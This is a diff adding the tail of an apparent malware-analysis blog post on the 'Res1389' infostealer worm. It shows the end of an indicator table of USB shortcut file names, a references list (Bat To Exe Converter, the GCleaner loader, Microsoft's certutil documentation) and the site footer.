+<code>ReadMe.lnk</code>, <code>SystemInfo.lnk</code>, <code>Documents.lnk</code>
+</td>
+<td>Shortcuts on USB drives</td>
+</tr>
+</tbody>
+</table>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="References">
+<a class="anchor" href="#References" aria-hidden="true"><span class="octicon octicon-link"></span></a>References<a class="anchor-link" href="#References"> </a>
+</h2>
+<ul>
+<li>
+<a href="https://www.f2ko.de/en/b2e.php">Bat To Exe Converter</a>, the tool that turns the scripts into EXE files</li>
+<li>
+<a href="https://loaderinsight.agency/?p=gcleaner">Loader Insight Agency: GCleaner</a>, the loader that delivers Res1389</li>
+<li>
+<a href="https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/certutil">certutil</a>, Microsoft documentation of the program that the worm uses for downloads</li>
+</ul>
+
+</div>
+</div>
+</div>
+</div>
+
+
+
+  </div><a class="u-url" href="/res1389/infostealer/worm/2026/12/31/res1389.html" hidden></a>
+</article>
+
+      </div>
+    </main><footer class="site-footer h-card">
+  <data class="u-url" href="/"></data>
+
+  <div class="wrapper">
+
+    <div class="footer-col-wrapper">
+      <div class="footer-col">
+        <p class="feed-subscribe">
+          <a href="/feed.xml">
+            <svg class="svg-icon orange">
+              <use xlink:href="/assets/minima-social-icons.svg#rss"></use>
+            </svg><span>Subscribe</span>
+          </a>
+        </p>
+      </div>
+      <div class="footer-col">
+        <p></p>
+      </div>
+    </div>
+
+    <div class="social-links"><ul class="social-media-list"></ul>
+</div>
+
+  </div>
+
+</footer>
+</body>
+
+</html>
